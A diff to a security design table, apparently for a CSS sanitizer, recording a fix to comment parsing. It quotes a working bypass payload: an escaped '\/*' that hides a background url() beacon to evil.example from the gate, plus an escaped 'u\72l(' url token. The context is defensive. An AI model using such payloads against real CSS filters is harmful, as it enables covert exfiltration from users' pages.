@@ -1205,7 +1205,7 @@ readers that ship.
 | File: symbol | Reads | Callers | #22 | Bytes |
 |---|---|---|---|---|
 | core/css-scan.js: `findCssExfil`, `findCssImports`, `IMPORT_URL_RE` | every off-device or script-bearing construct; each `@import` and its target | 3 (both gates, theme-core build) | yes | no |
-| core/css-comments.mjs: `eachCssRun`, `stripCssComments`, `maskCssComments` | the canonical comment walk (strings and unquoted `url(` aware); feeds css-scan, the theme chain and themes.js | 9 | yes (through css-scan) | yes |
+| core/css-comments.mjs: `eachCssRun`, `stripCssComments`, `maskCssComments` (**moved in P5c:** the runs are the tokenizer's comment, string and url tokens. The hand-written walk opened a comment at `\/*`, an escaped `/`, and masked the rest of the sheet, so `.x\/*{} section{background:url(https://evil.example/leak.png)}` passed `gateCss` and Chromium fetched the beacon; it also missed an escaped `u\72l(` url token. Every shipped sheet masks the same; test/unit/core/css-comments-differential.test.js holds the gates to the tokenizer, with the old walk, frozen in tools/segno-legacy/css-comments.mjs, as the failing arm. The mask reads each character about 3 times where the walk read it once: linear, and the engine bench showed no render change) | the canonical comment walk (strings and unquoted `url(` aware); feeds css-scan, the theme chain and themes.js | 9 | yes (through css-scan) | yes |
 | theme/gate.js: `ENGINE_THEME_IMPORT_RE` | a theme's `@import 'name'` allowlist | 8 | yes | no |
 | layout/gate.js (`gateCss`) | component CSS scoping and refusals, through css-scan | 8 | yes | no |
 | layout/ai.js: `nextOpen` and the block walk | whether a generated component's CSS stays scoped to its class | 2 | yes | no |
